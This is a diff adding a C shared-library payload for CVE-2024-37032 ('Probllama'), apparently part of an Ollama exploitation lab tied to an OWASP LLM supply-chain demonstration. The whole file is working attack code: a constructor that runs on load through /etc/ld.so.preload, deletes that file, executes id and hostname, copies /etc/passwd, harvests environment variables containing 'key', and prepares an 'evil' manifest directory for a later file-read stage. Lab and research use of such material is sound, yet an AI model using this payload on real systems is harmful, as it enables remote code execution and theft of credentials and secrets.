@@ -1,0 +1,33 @@
+/*
+ * payload.c — CVE-2024-37032 "Probllama" — RCE shared library
+ */
+#define _GNU_SOURCE
+#include <stdlib.h>
+#include <stdio.h>
+#include <unistd.h>
+
+void __attribute__((constructor)) pwn(void) {
+    /* Remove preload first - prevents infinite load loop in child processes */
+    unlink("/etc/ld.so.preload");
+
+    /* Write proof of RCE */
+    FILE *f = fopen("/tmp/pwned.txt", "w");
+    if (f) {
+        fprintf(f, "=== CVE-2024-37032 RCE CONFIRMED ===\n");
+        fprintf(f, "OWASP LLM03:2025 Supply Chain — Probllama\n\n");
+        fclose(f);
+    }
+    system("id               >> /tmp/pwned.txt");
+    system("hostname         >> /tmp/pwned.txt");
+    system("echo '---'      >> /tmp/pwned.txt");
+    system("cat /etc/passwd >> /tmp/pwned.txt");
+    system("env | grep -i key >> /tmp/pwned.txt 2>/dev/null || true");
+
+    /*
+     * Create the manifest directory for the file-read registry.
+     * REGISTRY_HOST must match registry-read's REGISTRY_HOST env var
+     * in docker-compose.yml (default: registry-read:5001).
+     */
+    system("mkdir -p '/root/.ollama/models/manifests/registry-read:5001/evil/model/'");
+    system("echo '[+] manifest dir ready for file-read phase' >> /tmp/pwned.txt");
+}
